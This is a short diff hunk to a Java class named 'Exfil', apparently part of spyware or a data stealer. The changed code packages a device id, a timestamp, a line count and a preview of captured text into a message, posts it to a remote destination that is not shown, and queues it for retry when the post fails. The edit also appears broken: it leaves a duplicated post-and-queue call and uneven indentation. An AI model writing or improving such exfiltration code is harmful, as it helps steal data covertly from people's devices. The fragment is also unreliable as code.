@@ -147,7 +147,9 @@ public class Exfil {
                     + "\n`aparelho:" + dev + "` `" + ts + "` `" + linhas + " linhas`"
                     + "\n```\n" + previa + "\n```";
 
-            if (!postar(conteudo, completo, nomeArquivo(tag, ts))) queue();
+            if (!postar(conteudo, completo, nomeArquivo(tag, ts))) {
+    queue(conteudo, completo, nomeArquivo(tag, ts), ts);
+            }
                 if (!postar(conteudo, completo, nomeArquivo(tag, ts))) queue(conteudo, completo, nomeArquivo(tag, ts), 90);
         }).start();
     }
